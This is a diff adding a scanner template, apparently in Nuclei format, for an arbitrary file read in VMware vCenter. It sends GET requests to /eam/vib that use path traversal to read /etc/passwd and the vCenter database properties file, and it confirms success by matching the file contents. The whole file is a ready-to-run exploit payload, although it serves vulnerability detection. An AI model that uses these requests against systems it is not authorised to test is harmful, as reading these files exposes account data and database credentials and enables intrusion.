@@ -1,0 +1,36 @@
+id: vmware-vcenter-arbitrary-file-read
+info:
+    name: vmware-vcenter-arbitrary-file-read
+    author: xlens
+    severity: medium
+    reference:
+        - https://t.co/LfvbyBUhF5
+    tags: xlens-seed,vmware-vcenter-arbitrary-file-read
+http:
+    - id: linux0
+      method: GET
+      path:
+        - '{{BaseURL}}/eam/vib?id=/etc/passwd'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: regex
+          part: body
+          regex:
+            - 'root:[x*]:0:0:'
+    - id: win0
+      method: GET
+      path:
+        - '{{BaseURL}}/eam/vib?id=C:\ProgramData\VMware\vCenterServer\cfg\vmware-vpx\vcdb.properties'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: word
+          part: body
+          words:
+            - org.postgresql.Driver
+flow: http(1) || http(0)
